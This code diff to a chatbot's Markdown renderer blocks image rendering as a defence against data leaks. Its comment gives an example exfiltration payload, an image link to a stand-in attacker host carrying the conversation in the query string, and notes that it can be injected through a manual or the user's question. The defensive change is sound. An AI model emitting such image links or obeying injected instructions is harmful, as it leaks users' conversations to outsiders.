@@ -85,13 +85,26 @@ const components: Components = {
 };
 
 /**
+ * Phase 8 (D2): images are never rendered. An image in the model's answer would make the browser
+ * fetch an outside URL, which can leak the conversation (`![](https://attacker/?q=…)`, injected
+ * through a manual or the question). The manuals have no images by project rule.
+ * REVISIT THIS BLOCK if the chat ever accepts images (and the CSP img-src with it).
+ */
+const DISALLOWED = ["img"];
+
+/**
  * Markdown for the bot's answers: GFM (tables, lists), citations as badges,
- * links in a new tab. Raw HTML is NOT interpreted (it shows up as text).
+ * links in a new tab. Raw HTML is NOT interpreted (it shows up as text); images are dropped.
  */
 export function Markdown({ text }: { text: string }) {
   return (
     <div className="break-words leading-relaxed">
-      <ReactMarkdown remarkPlugins={[remarkGfm, remarkCitations]} components={components}>
+      <ReactMarkdown
+        remarkPlugins={[remarkGfm, remarkCitations]}
+        components={components}
+        disallowedElements={DISALLOWED}
+        unwrapDisallowed
+      >
         {text}
       </ReactMarkdown>
     </div>
